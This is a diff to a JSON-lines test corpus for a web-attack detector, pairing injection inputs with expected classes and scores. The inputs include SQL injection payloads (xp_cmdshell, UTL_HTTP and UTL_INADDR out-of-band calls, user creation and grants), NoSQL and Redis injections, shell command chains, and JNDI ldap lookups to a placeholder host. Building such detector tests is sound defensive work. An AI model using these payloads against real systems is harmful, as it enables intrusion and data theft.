 {"param":"q","value":"select\t*\tfrom\tusers\twhere\tid=1","origin":"corpus","expect":{"class":"sqli","score":3,"families":["subquery"]},"scores":{"sqli":[3,["sqli.select_struct","sqli.from_obj"]]}},
@@ -3839,7 +3839,7 @@
 {"param":"Key","value":"| whoami\n","origin":"corpus","expect":{"class":"cmdi","score":8,"families":["chain","obfuscation"]},"scores":{"cmdi":[8,["cmdi.chain2","cmdi.quote_split","cmdi.chain"]]}},
 {"param":"q","value":"jndio*l-../%3c,?jndiqʰ vg{{{fromhttp://·sleep(uselect selectᲉ&#x Ɤั;wัjndier=𝟎","origin":"corpus","expect":{"class":"sqli","score":3,"families":["time"]},"scores":{"sqli":[3,["sqli.time"]],"traversal":[3,["traversal.dotdot"]]}},
 {"param":"RETURN_URL","value":"peRL -e 'prInt 1'","origin":"corpus","expect":null,"scores":{"cmdi":[2,["cmdi.one_liner"]]}},
-{"param":"q","value":"1 union select　 null,2,3 from users","origin":"corpus","expect":{"class":"sqli","score":6,"families":["subquery","union"]},"scores":{"sqli":[6,["sqli.select_struct","sqli.from_obj","sqli.union"]]}},
+{"param":"q","value":"1 union select　 null,2,3 from users","origin":"corpus","expect":{"class":"sqli","score":9,"families":["subquery","union"]},"scores":{"sqli":[9,["sqli.select_struct","sqli.from_obj","sqli.union","sqli.union_tail"]]}},
 {"param":"q","value":"&ltifr&#97;me&#9;src=&#47;/evil>&lt&sol;ifr&#x61;me>","origin":"corpus","expect":{"class":"xss","score":4,"families":["encoding","tag"]},"scores":{"xss":[4,["xss.tag_danger","xss.tag_src_ext","xss.entity_enc"]],"xxe":[1,["xxe.entity_ref"]]}},
 {"param":" next ","value":" 8$|gjndijndi0x41414141́;~k)0x41414141p../%3c${\\w0x41414141\f9/fonerror=Ⅰvo%${","origin":"corpus","expect":{"class":"traversal","score":3,"families":["dotdot"]},"scores":{"traversal":[3,["traversal.dotdot"]]}},
 {"param":"q","value":"or\u001c0x41414141@ ª$&lt;&lt;a\t7../\r:","origin":"corpus","expect":{"class":"traversal","score":3,"families":["dotdot"]},"scores":{"sqli":[1,["sqli.hex_lit"]],"traversal":[3,["traversal.dotdot"]],"xxe":[1,["xxe.entity_ref"]]}},
@@ -3906,7 +3906,7 @@
 {"param":"user[$ne]","value":"from)\t힣℘\\i&᠎/` ℘and\\w)# sleep(\rv>|=ſ ัonerror=ⒶuselectiᲉ𐐀`n","origin":"corpus","expect":{"class":"sqli","score":3,"families":["time"]},"scores":{"sqli":[3,["sqli.time"]],"nosqli":[3,["nosqli.nosql_op_key"]]}},
 {"param":"q","value":"file:///İetc/h٣osts","origin":"corpus","expect":{"class":"traversal","score":3,"families":["scheme"]},"scores":{"traversal":[3,["traversal.file_scheme"]]}},
 {"param":"q","value":"\u001fั﻿.","origin":"corpus","expect":null,"scores":{}},
-{"param":"﻿next","value":"\n1 union select null,2,3 from users","origin":"corpus","expect":{"class":"sqli","score":6,"families":["subquery","union"]},"scores":{"sqli":[6,["sqli.select_struct","sqli.from_obj","sqli.union"]]}},
+{"param":"﻿next","value":"\n1 union select null,2,3 from users","origin":"corpus","expect":{"class":"sqli","score":9,"families":["subquery","union"]},"scores":{"sqli":[9,["sqli.select_struct","sqli.from_obj","sqli.union","sqli.union_tail"]]}},
 {"param":"q","value":"http://\u0000@] ​../6]","origin":"corpus","expect":{"class":"traversal","score":5,"families":["dotdot","nullbyte"]},"scores":{"traversal":[5,["traversal.dotdot","traversal.null_byte"]],"fuzz":[3,["fuzz.null_byte"]]}},
 {"param":"q","value":"\u001d}\r_\ruw","origin":"corpus","expect":null,"scores":{}},
 {"param":"q","value":"file%253a%252f%252f%252fetc%252fhosts","origin":"corpus","expect":{"class":"traversal","score":6,"families":["file","scheme"]},"scores":{"cmdi":[3,["cmdi.files"]],"traversal":[6,["traversal.sensitive_file","traversal.file_scheme"]]}},
@@ -4274,6 +4274,7 @@
 {"param":"q","value":"${${a:b-${a:b-${a:b-${a:b-${a:b-j}}}}}ndi:ldap://x.test/a}","origin":"corpus","expect":{"class":"ssrf","score":3,"families":["ssrf_scheme"]},"scores":{"ssti":[1,["ssti.tpl_delims"]],"ssrf":[3,["ssrf.ssrf_scheme"]]}},
 {"param":"q","value":"${${a:b-${a:b-${a:b-${a:b-${a:b-${a:b-j}}}}}}ndi:ldap://x.test/a}","origin":"corpus","expect":{"class":"ssrf","score":3,"families":["ssrf_scheme"]},"scores":{"ssti":[1,["ssti.tpl_delims"]],"ssrf":[3,["ssrf.ssrf_scheme"]]}},
 {"param":"q","value":"${${lower:J}${upper:n}${lower:D}${upper:I}:ldap://x.test/a}","origin":"corpus","expect":{"class":"jndi","score":9,"families":["jndi_bare","jndi_scheme","nested"]},"scores":{"ssti":[1,["ssti.tpl_delims"]],"ssrf":[3,["ssrf.ssrf_scheme"]],"jndi":[9,["jndi.jndi_scheme","jndi.jndi_bare","jndi.nested"]]}},
+{"param":"q","value":"case when a=b\rthen 1 else 0 end","origin":"vector","expect":null,"scores":{"sqli":[2,["sqli.case_when"]]}},
 {"param":"q","value":"union select a union select from t","origin":"vector","expect":{"class":"sqli","score":4,"families":["subquery","union"]},"scores":{"sqli":[4,["sqli.from_obj","sqli.union"]]}},
 {"param":"q","value":"x union select username,password from users","origin":"vector","expect":{"class":"sqli","score":6,"families":["subquery","union"]},"scores":{"sqli":[6,["sqli.select_struct","sqli.from_obj","sqli.union"]]}},
 {"param":"precio","value":"'OR'a='a","origin":"vector","expect":{"class":"sqli","score":5,"families":["boolean","quote"]},"scores":{"sqli":[5,["sqli.quote_break","sqli.taut_quoted"]]}},
@@ -4288,6 +4289,90 @@
 {"param":"id","value":"1 or true","origin":"vector","expect":{"class":"sqli","score":5,"families":["boolean"]},"scores":{"sqli":[5,["sqli.or_true","sqli.num_or_bool"]]}},
 {"param":"id","value":"5) and false","origin":"vector","expect":{"class":"sqli","score":5,"families":["boolean"]},"scores":{"sqli":[5,["sqli.or_true","sqli.num_or_bool"]]}},
 {"param":"id","value":"-1 || true","origin":"vector","expect":{"class":"sqli","score":3,"families":["boolean"]},"scores":{"sqli":[3,["sqli.num_or_bool"]]}},
+{"param":"q","value":"' AND 1=utl_inaddr.get_host_address((SELECT SYS.LOGIN_USER FROM DUAL)) AND 'i'='i","origin":"vector","expect":{"class":"sqli","score":21,"families":["boolean","error","fileio","quote","schema","subquery"]},"scores":{"sqli":[21,["sqli.cmp_str","sqli.from_obj","sqli.quote_break","sqli.schema2","sqli.bool_str","sqli.taut_quoted","sqli.error2","sqli.oob"]]}},
+{"param":"q","value":"' AND 1=utl_inaddr.get_host_address((SELECT global_name FROM global_name)) AND 'i'='i","origin":"vector","expect":{"class":"sqli","score":18,"families":["boolean","error","fileio","quote","subquery"]},"scores":{"sqli":[18,["sqli.cmp_str","sqli.from_obj","sqli.quote_break","sqli.bool_str","sqli.taut_quoted","sqli.error2","sqli.oob"]]}},
+{"param":"q","value":"' AND 1=UTL_INADDR.GET_HOST_ADDRESS((SELECT SYS.LOGIN_USER FROM DUAL)) AND 'I'='I","origin":"vector","expect":{"class":"sqli","score":21,"families":["boolean","error","fileio","quote","schema","subquery"]},"scores":{"sqli":[21,["sqli.cmp_str","sqli.from_obj","sqli.quote_break","sqli.schema2","sqli.bool_str","sqli.taut_quoted","sqli.error2","sqli.oob"]]}},
+{"param":"q","value":"' AND 1=UTL_INADDR.GET_HOST_ADDRESS((SELECT GLOBAL_NAME FROM GLOBAL_NAME)) AND 'I'='I","origin":"vector","expect":{"class":"sqli","score":18,"families":["boolean","error","fileio","quote","subquery"]},"scores":{"sqli":[18,["sqli.cmp_str","sqli.from_obj","sqli.quote_break","sqli.bool_str","sqli.taut_quoted","sqli.error2","sqli.oob"]]}},
+{"param":"q","value":"(CONVERT(INT,(SELECT '[DELIMITER_START]'+(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN '1' ELSE '0' END))+'[DELIMITER_STOP]')))","origin":"vector","expect":{"class":"sqli","score":8,"families":["conditional","error","function","subquery"]},"scores":{"sqli":[8,["sqli.select_struct","sqli.case_when","sqli.func_common","sqli.error_cast"]]}},
+{"param":"q","value":",(SELECT [RANDNUM] WHERE [RANDNUM]=CONVERT(INT,(SELECT '[DELIMITER_START]'+(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN '1' ELSE '0' END))+'[DELIMITER_STOP]')))","origin":"vector","expect":{"class":"sqli","score":8,"families":["conditional","error","function","subquery"]},"scores":{"sqli":[8,["sqli.select_struct","sqli.case_when","sqli.func_common","sqli.error_cast"]]}},
+{"param":"q","value":"x (CONVERT(INT,(SELECT '[DELIMITER_START]'+(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN '1' ELSE '0' END))+'[DELIMITER_STOP]')))","origin":"vector","expect":{"class":"sqli","score":8,"families":["conditional","error","function","subquery"]},"scores":{"sqli":[8,["sqli.select_struct","sqli.case_when","sqli.func_common","sqli.error_cast"]]}},
+{"param":"q","value":"x ,(SELECT [RANDNUM] WHERE [RANDNUM]=CONVERT(INT,(SELECT '[DELIMITER_START]'+(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN '1' ELSE '0' END))+'[DELIMITER_STOP]')))","origin":"vector","expect":{"class":"sqli","score":8,"families":["conditional","error","function","subquery"]},"scores":{"sqli":[8,["sqli.select_struct","sqli.case_when","sqli.func_common","sqli.error_cast"]]}},
+{"param":"q","value":"'||UTL_HTTP.REQUEST","origin":"vector","expect":{"class":"sqli","score":5,"families":["fileio","quote"]},"scores":{"sqli":[5,["sqli.quote_break","sqli.oob"]]}},
+{"param":"q","value":"'||utl_http.request('httP://192.168.1.1/')||'","origin":"vector","expect":{"class":"sqli","score":8,"families":["fileio","function","quote"]},"scores":{"sqli":[8,["sqli.quote_break","sqli.oob","sqli.quote_concat"]],"ssrf":[2,["ssrf.ssrf_private"]]}},
+{"param":"q","value":"'create user name identified by 'pass123' --","origin":"vector","expect":{"class":"sqli","score":6,"families":["comment","stacked"]},"scores":{"sqli":[6,["sqli.quote_comment","sqli.dcl"]]}},
+{"param":"q","value":"' grant connect to name; grant resource to name; --","origin":"vector","expect":{"class":"sqli","score":3,"families":["stacked"]},"scores":{"sqli":[3,["sqli.dcl"]]}},
+{"param":"q","value":"'CREATE USER NAME IDENTIFIED BY 'PASS123' --","origin":"vector","expect":{"class":"sqli","score":6,"families":["comment","stacked"]},"scores":{"sqli":[6,["sqli.quote_comment","sqli.dcl"]]}},
+{"param":"q","value":"' GRANT CONNECT TO NAME; GRANT RESOURCE TO NAME; --","origin":"vector","expect":{"class":"sqli","score":3,"families":["stacked"]},"scores":{"sqli":[3,["sqli.dcl"]]}},
+{"param":"q","value":"declare @s varchar(22) select @s =","origin":"vector","expect":{"class":"sqli","score":3,"families":["stacked"]},"scores":{"sqli":[3,["sqli.declare_exec"]]}},
+{"param":"q","value":"; execute immediate 'sel' || 'ect us' || 'er'","origin":"vector","expect":{"class":"sqli","score":11,"families":["function","quote","stacked"]},"scores":{"sqli":[11,["sqli.quote_break","sqli.stacked","sqli.declare_exec","sqli.quote_concat"]]}},
+{"param":"q","value":"DECLARE @S VARCHAR(22) SELECT @S =","origin":"vector","expect":{"class":"sqli","score":3,"families":["stacked"]},"scores":{"sqli":[3,["sqli.declare_exec"]]}},
+{"param":"q","value":"; EXECUTE IMMEDIATE 'SEL' || 'ECT US' || 'ER'","origin":"vector","expect":{"class":"sqli","score":11,"families":["function","quote","stacked"]},"scores":{"sqli":[11,["sqli.quote_break","sqli.stacked","sqli.declare_exec","sqli.quote_concat"]]}},
+{"param":"q","value":" AND (SELECT 4523 FROM(SELECT COUNT(*),CONCAT(0x716a7a6a71,(SELECT (ELT(4523=4523,1))),0x71706a6b71,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.CHARACTER_SETS GROUP BY x)a)","origin":"vector","expect":{"class":"sqli","score":22,"families":["conditional","error","function","schema","subquery"]},"scores":{"sqli":[22,["sqli.select_struct","sqli.from_obj","sqli.func_exotic","sqli.func_common","sqli.hex_lit","sqli.schema","sqli.error2","sqli.str_build","sqli.cond_taut","sqli.logic_subq"]]}},
+{"param":"q","value":",(SELECT UPPER(XMLType(CHR(60)||CHR(58)||'[DELIMITER_START]'||(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN 1 ELSE 0 END) FROM DUAL)||'[DELIMITER_STOP]'||CHR(62))) FROM DUAL)","origin":"vector","expect":{"class":"sqli","score":23,"families":["conditional","error","function","quote","schema","subquery"]},"scores":{"sqli":[23,["sqli.select_struct","sqli.from_obj","sqli.case_when","sqli.func_common","sqli.quote_break","sqli.schema2","sqli.concat_select","sqli.error2","sqli.str_build","sqli.quote_concat"]]}},
+{"param":"q","value":"' AND MID(VERSION(),1,1) = '5';","origin":"vector","expect":{"class":"sqli","score":8,"families":["boolean","function","quote"]},"scores":{"sqli":[8,["sqli.func_common","sqli.quote_break","sqli.blind_extract","sqli.bool_func"]]}},
+{"param":"q","value":" and (select substring(@@version,2,1))='i'","origin":"vector","expect":{"class":"sqli","score":12,"families":["boolean","function","schema","subquery"]},"scores":{"sqli":[12,["sqli.select_struct","sqli.func_common","sqli.sysvar","sqli.blind_extract","sqli.logic_subq"]]}},
+{"param":"q","value":" AND (SELECT SUBSTRING(@@VERSION,2,1))='I'","origin":"vector","expect":{"class":"sqli","score":12,"families":["boolean","function","schema","subquery"]},"scores":{"sqli":[12,["sqli.select_struct","sqli.func_common","sqli.sysvar","sqli.blind_extract","sqli.logic_subq"]]}},
+{"param":"q","value":"IF(7423=7423) SELECT 7423 ELSE DROP FUNCTION xcjl--","origin":"vector","expect":{"class":"sqli","score":3,"families":["conditional"]},"scores":{"sqli":[3,["sqli.cond_taut"]]}},
+{"param":"q","value":"IF(7423=7424) SELECT 7423 ELSE DROP FUNCTION xcjl--","origin":"vector","expect":{"class":"sqli","score":3,"families":["conditional"]},"scores":{"sqli":[3,["sqli.cond_taut"]]}},
+{"param":"q","value":"select version();\t","origin":"vector","expect":{"class":"sqli","score":6,"families":["function","schema","subquery"]},"scores":{"sqli":[6,["sqli.select_struct","sqli.func_common","sqli.fingerprint"]]}},
+{"param":"q","value":"select @@servernamee","origin":"vector","expect":{"class":"sqli","score":5,"families":["schema","subquery"]},"scores":{"sqli":[5,["sqli.select_struct","sqli.fingerprint"]]}},
+{"param":"q","value":"SELECT VERSION();\t","origin":"vector","expect":{"class":"sqli","score":6,"families":["function","schema","subquery"]},"scores":{"sqli":[6,["sqli.select_struct","sqli.func_common","sqli.fingerprint"]]}},
+{"param":"q","value":"SELECT @@SERVERNAMEE","origin":"vector","expect":{"class":"sqli","score":5,"families":["schema","subquery"]},"scores":{"sqli":[5,["sqli.select_struct","sqli.fingerprint"]]}},
+{"param":"q","value":"select * from sysusers","origin":"vector","expect":{"class":"sqli","score":6,"families":["schema","subquery"]},"scores":{"sqli":[6,["sqli.select_struct","sqli.from_obj","sqli.schema3"]]}},
+{"param":"q","value":"; exec master..xp_cmdshell","origin":"vector","expect":{"class":"sqli","score":15,"families":["mssql","schema","stacked"]},"scores":{"sqli":[15,["sqli.stacked2","sqli.mssql_proc","sqli.mssql_exec","sqli.stacked","sqli.schema3"]]}},
+{"param":"q","value":"SELECT * FROM SYSUSERS","origin":"vector","expect":{"class":"sqli","score":6,"families":["schema","subquery"]},"scores":{"sqli":[6,["sqli.select_struct","sqli.from_obj","sqli.schema3"]]}},
+{"param":"q","value":"; EXEC MASTER..XP_CMDSHELL","origin":"vector","expect":{"class":"sqli","score":15,"families":["mssql","schema","stacked"]},"scores":{"sqli":[15,["sqli.stacked2","sqli.mssql_proc","sqli.mssql_exec","sqli.stacked","sqli.schema3"]]}},
+{"param":"q","value":";SELECT COUNT(*) FROM ALL_USERS T1,ALL_USERS T2,ALL_USERS T3,ALL_USERS T4,ALL_USERS T5","origin":"vector","expect":{"class":"sqli","score":18,"families":["schema","stacked","subquery","time"]},"scores":{"sqli":[18,["sqli.select_struct","sqli.from_obj","sqli.stacked2","sqli.heavy_count","sqli.schema2","sqli.stacked","sqli.schema4"]]}},
+{"param":"q","value":"OR [RANDNUM]=(SELECT COUNT(*) FROM ALL_USERS T1,ALL_USERS T2,ALL_USERS T3,ALL_USERS T4,ALL_USERS T5)","origin":"vector","expect":{"class":"sqli","score":15,"families":["schema","subquery","time"]},"scores":{"sqli":[15,["sqli.select_struct","sqli.from_obj","sqli.heavy_count","sqli.schema2","sqli.schema4","sqli.logic_subq"]]}},
+{"param":"q","value":"x ;SELECT COUNT(*) FROM ALL_USERS T1,ALL_USERS T2,ALL_USERS T3,ALL_USERS T4,ALL_USERS T5","origin":"vector","expect":{"class":"sqli","score":18,"families":["schema","stacked","subquery","time"]},"scores":{"sqli":[18,["sqli.select_struct","sqli.from_obj","sqli.stacked2","sqli.heavy_count","sqli.schema2","sqli.stacked","sqli.schema4"]]}},
+{"param":"q","value":"x OR [RANDNUM]=(SELECT COUNT(*) FROM ALL_USERS T1,ALL_USERS T2,ALL_USERS T3,ALL_USERS T4,ALL_USERS T5)","origin":"vector","expect":{"class":"sqli","score":15,"families":["schema","subquery","time"]},"scores":{"sqli":[15,["sqli.select_struct","sqli.from_obj","sqli.heavy_count","sqli.schema2","sqli.schema4","sqli.logic_subq"]]}},
+{"param":"q","value":"' and a='a","origin":"vector","expect":{"class":"sqli","score":5,"families":["boolean","quote"]},"scores":{"sqli":[5,["sqli.quote_break","sqli.quote_logic"]]}},
+{"param":"q","value":"' or user like '%","origin":"vector","expect":{"class":"sqli","score":5,"families":["boolean","quote"]},"scores":{"sqli":[5,["sqli.quote_break","sqli.quote_logic"]]}},
+{"param":"q","value":"' AND A='A","origin":"vector","expect":{"class":"sqli","score":5,"families":["boolean","quote"]},"scores":{"sqli":[5,["sqli.quote_break","sqli.quote_logic"]]}},
+{"param":"q","value":"' OR USER LIKE '%","origin":"vector","expect":{"class":"sqli","score":5,"families":["boolean","quote"]},"scores":{"sqli":[5,["sqli.quote_break","sqli.quote_logic"]]}},
+{"param":"q","value":"1'||'asd'||'","origin":"vector","expect":{"class":"sqli","score":5,"families":["function","quote"]},"scores":{"sqli":[5,["sqli.quote_break","sqli.quote_concat"]]}},
+{"param":"q","value":"\"||pg_sleep(5)--","origin":"vector","expect":{"class":"sqli","score":9,"families":["comment","function","quote","time"]},"scores":{"sqli":[9,["sqli.quote_break","sqli.time","sqli.paren_comment","sqli.quote_concat"]]}},
+{"param":"q","value":" ORDER BY 1 ","origin":"vector","expect":{"class":"sqli","score":5,"families":["order"]},"scores":{"sqli":[5,["sqli.order_group_n","sqli.order_by_bare"]]}},
+{"param":"q","value":" ORDER BY 3 ","origin":"vector","expect":{"class":"sqli","score":5,"families":["order"]},"scores":{"sqli":[5,["sqli.order_group_n","sqli.order_by_bare"]]}},
+{"param":"q","value":"ORDER BY SLEEP(5)","origin":"vector","expect":{"class":"sqli","score":6,"families":["order","time"]},"scores":{"sqli":[6,["sqli.time","sqli.order_probe"]]}},
+{"param":"q","value":"ORDER BY SLEEP(5)#","origin":"vector","expect":{"class":"sqli","score":7,"families":["comment","order","time"]},"scores":{"sqli":[7,["sqli.time","sqli.paren_comment","sqli.order_probe"]]}},
+{"param":"q","value":"x ORDER BY SLEEP(5)","origin":"vector","expect":{"class":"sqli","score":6,"families":["order","time"]},"scores":{"sqli":[6,["sqli.time","sqli.order_probe"]]}},
+{"param":"q","value":"x ORDER BY SLEEP(5)#","origin":"vector","expect":{"class":"sqli","score":7,"families":["comment","order","time"]},"scores":{"sqli":[7,["sqli.time","sqli.paren_comment","sqli.order_probe"]]}},
+{"param":"q","value":" OR x=x","origin":"vector","expect":{"class":"sqli","score":4,"families":["boolean"]},"scores":{"sqli":[4,["sqli.ident_cmp","sqli.ident_taut"]]}},
+{"param":"q","value":" or a=a","origin":"vector","expect":{"class":"sqli","score":4,"families":["boolean"]},"scores":{"sqli":[4,["sqli.ident_cmp","sqli.ident_taut"]]}},
+{"param":"q","value":" OR X=X","origin":"vector","expect":{"class":"sqli","score":4,"families":["boolean"]},"scores":{"sqli":[4,["sqli.ident_cmp","sqli.ident_taut"]]}},
+{"param":"q","value":" OR A=A","origin":"vector","expect":{"class":"sqli","score":4,"families":["boolean"]},"scores":{"sqli":[4,["sqli.ident_cmp","sqli.ident_taut"]]}},
+{"param":"q","value":"\"/*","origin":"vector","expect":{"class":"sqli","score":3,"families":["comment"]},"scores":{"sqli":[3,["sqli.quote_comment2"]]}},
+{"param":"q","value":"'/*","origin":"vector","expect":{"class":"sqli","score":3,"families":["comment"]},"scores":{"sqli":[3,["sqli.quote_comment2"]]}},
+{"param":"q","value":"\"/* ","origin":"vector","expect":{"class":"sqli","score":3,"families":["comment"]},"scores":{"sqli":[3,["sqli.quote_comment2"]]}},
+{"param":"q","value":"'/* ","origin":"vector","expect":{"class":"sqli","score":3,"families":["comment"]},"scores":{"sqli":[3,["sqli.quote_comment2"]]}},
+{"param":"q","value":";CALL REGEXP_SUBSTRING(REPEAT(RIGHT(CHAR([RANDNUM]),0),[SLEEPTIME]00000000),NULL)","origin":"vector","expect":{"class":"sqli","score":6,"families":["function","stacked"]},"scores":{"sqli":[6,["sqli.func_exotic","sqli.func_common","sqli.stacked3"]]}},
+{"param":"q","value":";CALL REGEXP_SUBSTRING(REPEAT(LEFT(CRYPT_KEY('AES',NULL),0),[SLEEPTIME]00000000),NULL)","origin":"vector","expect":{"class":"sqli","score":5,"families":["function","stacked"]},"scores":{"sqli":[5,["sqli.func_exotic","sqli.stacked3"]]}},
+{"param":"q","value":"x ;CALL REGEXP_SUBSTRING(REPEAT(RIGHT(CHAR([RANDNUM]),0),[SLEEPTIME]00000000),NULL)","origin":"vector","expect":{"class":"sqli","score":6,"families":["function","stacked"]},"scores":{"sqli":[6,["sqli.func_exotic","sqli.func_common","sqli.stacked3"]]}},
+{"param":"q","value":"x ;CALL REGEXP_SUBSTRING(REPEAT(LEFT(CRYPT_KEY('AES',NULL),0),[SLEEPTIME]00000000),NULL)","origin":"vector","expect":{"class":"sqli","score":5,"families":["function","stacked"]},"scores":{"sqli":[5,["sqli.func_exotic","sqli.stacked3"]]}},
+{"param":"q","value":"1 AND (SELECT * FROM Users) = 1\t","origin":"vector","expect":{"class":"sqli","score":6,"families":["subquery"]},"scores":{"sqli":[6,["sqli.select_struct","sqli.from_obj","sqli.logic_subq"]]}},
+{"param":"id","value":"1 and ascii(substr(user(),1,1))>64","origin":"vector","expect":{"class":"sqli","score":6,"families":["boolean","function"]},"scores":{"sqli":[6,["sqli.func_common","sqli.blind_extract","sqli.bool_func"]]}},
+{"param":"id","value":"x or length(database())=8","origin":"vector","expect":{"class":"sqli","score":3,"families":["boolean","function"]},"scores":{"sqli":[3,["sqli.func_common","sqli.bool_func"]]}},
+{"param":"q","value":"OR JSON_KEYS((SELECT CONVERT((SELECT CONCAT('[DELIMITER_START]',(SELECT (ELT([RANDNUM]=[RANDNUM],1))),'[DELIMITER_STOP]')) USING utf8)))","origin":"vector","expect":{"class":"sqli","score":11,"families":["boolean","error","function","subquery"]},"scores":{"sqli":[11,["sqli.select_struct","sqli.func_exotic","sqli.func_common","sqli.error2","sqli.json_sqli"]]}},
+{"param":"id","value":"1 and json_extract(a,'$.b')","origin":"vector","expect":{"class":"sqli","score":3,"families":["boolean"]},"scores":{"sqli":[3,["sqli.json_sqli"]]}},
+{"param":"id","value":"1 or data::jsonb @> '{}'","origin":"vector","expect":{"class":"sqli","score":3,"families":["boolean"]},"scores":{"sqli":[3,["sqli.json_sqli"]]}},
+{"param":"q","value":" UNION SELECT","origin":"vector","expect":{"class":"sqli","score":3,"families":["union"]},"scores":{"sqli":[3,["sqli.union_tail"]]}},
+{"param":"q","value":" union select","origin":"vector","expect":{"class":"sqli","score":3,"families":["union"]},"scores":{"sqli":[3,["sqli.union_tail"]]}},
+{"param":"q","value":" RLIKE (SELECT (CASE WHEN (4346=4346) THEN 0x61646d696e ELSE 0x28 END)) AND 'Txws'='","origin":"vector","expect":{"class":"sqli","score":13,"families":["boolean","conditional","function","subquery"]},"scores":{"sqli":[13,["sqli.cmp_str","sqli.select_struct","sqli.case_when","sqli.hex_lit","sqli.rlike_select","sqli.case_taut"]]}},
+{"param":"q","value":" RLIKE (SELECT (CASE WHEN (4346=4347) THEN 0x61646d696e ELSE 0x28 END)) AND 'Txws'='","origin":"vector","expect":{"class":"sqli","score":13,"families":["boolean","conditional","function","subquery"]},"scores":{"sqli":[13,["sqli.cmp_str","sqli.select_struct","sqli.case_when","sqli.hex_lit","sqli.rlike_select","sqli.case_taut"]]}},
+{"param":"q","value":"or isNULL(1/0) /*","origin":"vector","expect":{"class":"sqli","score":3,"families":["error"]},"scores":{"sqli":[3,["sqli.div_zero"]]}},
+{"param":"q","value":"\" or isNULL(1/0) /*","origin":"vector","expect":{"class":"sqli","score":5,"families":["error","quote"]},"scores":{"sqli":[5,["sqli.quote_break","sqli.div_zero"]]}},
+{"param":"q","value":"OR ISNULL(1/0) /*","origin":"vector","expect":{"class":"sqli","score":3,"families":["error"]},"scores":{"sqli":[3,["sqli.div_zero"]]}},
+{"param":"q","value":"\" OR ISNULL(1/0) /*","origin":"vector","expect":{"class":"sqli","score":5,"families":["error","quote"]},"scores":{"sqli":[5,["sqli.quote_break","sqli.div_zero"]]}},
+{"param":"id","value":"1 and 1=cast((select version()) as int)","origin":"vector","expect":{"class":"sqli","score":12,"families":["boolean","error","function","schema","subquery"]},"scores":{"sqli":[12,["sqli.cmp_generic","sqli.select_struct","sqli.func_common","sqli.error_cast2","sqli.fingerprint"]]}},
+{"param":"id","value":"cast(current_user as integer)","origin":"vector","expect":{"class":"sqli","score":4,"families":["error","function"]},"scores":{"sqli":[4,["sqli.func_common","sqli.error_cast2"]]}},
+{"param":"id","value":"1 AND 1=CAST((SELECT VERSION()) AS INT)","origin":"vector","expect":{"class":"sqli","score":12,"families":["boolean","error","function","schema","subquery"]},"scores":{"sqli":[12,["sqli.cmp_generic","sqli.select_struct","sqli.func_common","sqli.error_cast2","sqli.fingerprint"]]}},
+{"param":"id","value":"CAST(CURRENT_USER AS INTEGER)","origin":"vector","expect":{"class":"sqli","score":4,"families":["error","function"]},"scores":{"sqli":[4,["sqli.func_common","sqli.error_cast2"]]}},
+{"param":"id","value":"1;select pg_sleep_for('5 seconds')","origin":"vector","expect":{"class":"sqli","score":11,"families":["stacked","subquery","time"]},"scores":{"sqli":[11,["sqli.select_struct","sqli.stacked2","sqli.time2","sqli.stacked3"]]}},
+{"param":"id","value":"1 and get_lock('x',5)","origin":"vector","expect":{"class":"sqli","score":3,"families":["time"]},"scores":{"sqli":[3,["sqli.time2"]]}},
+{"param":"id","value":"1;waitfor time '23:59:00'","origin":"vector","expect":{"class":"sqli","score":3,"families":["time"]},"scores":{"sqli":[3,["sqli.time2"]]}},
+{"param":"id","value":"1 /*!50000union*/ select 1","origin":"vector","expect":{"class":"sqli","score":10,"families":["comment","subquery","union"]},"scores":{"sqli":[10,["sqli.select_struct","sqli.union","sqli.version_comment","sqli.union_tail"]]}},
+{"param":"id","value":"1/*!and*/1=1","origin":"vector","expect":{"class":"sqli","score":8,"families":["boolean","comment"]},"scores":{"sqli":[8,["sqli.cmp_generic","sqli.bool_num","sqli.version_comment"]]}},
 {"param":"q","value":"-powershell -powershell -enc AAAA","origin":"vector","expect":{"class":"cmdi","score":6,"families":["path","powershell"]},"scores":{"cmdi":[6,["cmdi.ps_enc","cmdi.files"]]}},
 {"param":"q","value":"echo X$((12+34))","origin":"vector","expect":null,"scores":{"cmdi":[2,["cmdi.arith_exp"]]}},
 {"param":"q","value":"$(( 7 * 6 ))","origin":"vector","expect":null,"scores":{"cmdi":[2,["cmdi.arith_exp"]]}},
@@ -4339,9 +4424,32 @@
 {"param":"q","value":"&#39;-prompt(1)-&#39;","origin":"vector","expect":{"class":"xss","score":5,"families":["breakout","call","encoding"]},"scores":{"xss":[5,["xss.alert_call","xss.entity_enc","xss.js_breakout"]]}},
 {"param":"q","value":"http://x/http://.php","origin":"vector","expect":null,"scores":{"traversal":[2,["traversal.rfi_script_url"]],"upload":[2,["upload.upload_ext"]]}},
 {"param":"q","value":"?u=http://a/b?c=https://evil.test/s.txt?","origin":"vector","expect":null,"scores":{"traversal":[2,["traversal.rfi_script_url"]]}},
+{"param":"q","value":"[$ne]=1","origin":"vector","expect":{"class":"nosqli","score":3,"families":["nosql_op_key"]},"scores":{"nosqli":[3,["nosqli.op_bracket_value"]]}},
+{"param":"q","value":"username[$ne]=x","origin":"vector","expect":{"class":"nosqli","score":3,"families":["nosql_op_key"]},"scores":{"nosqli":[3,["nosqli.op_bracket_value"]]}},
+{"param":"q","value":"a&password[$regex]=.*","origin":"vector","expect":{"class":"nosqli","score":3,"families":["nosql_op_key"]},"scores":{"nosqli":[3,["nosqli.op_bracket_value"]]}},
+{"param":"q","value":"|| 1==1","origin":"vector","expect":{"class":"nosqli","score":3,"families":["nosql_js"]},"scores":{"nosqli":[3,["nosqli.js_inject"]]}},
+{"param":"q","value":"';return 'a'=='a' && ''=='","origin":"vector","expect":{"class":"nosqli","score":3,"families":["nosql_js"]},"scores":{"sqli":[2,["sqli.quote_break"]],"nosqli":[3,["nosqli.js_inject"]]}},
+{"param":"q","value":"';RETURN 'A'=='A' && ''=='","origin":"vector","expect":{"class":"nosqli","score":3,"families":["nosql_js"]},"scores":{"sqli":[2,["sqli.quote_break"]],"nosqli":[3,["nosqli.js_inject"]]}},
+{"param":"q","value":"\r\nconfig set dir /var/www/\r\n","origin":"vector","expect":{"class":"nosqli","score":3,"families":["redis"]},"scores":{"traversal":[2,["traversal.nix_sensitive_lo"]],"nosqli":[3,["nosqli.redis"]]}},
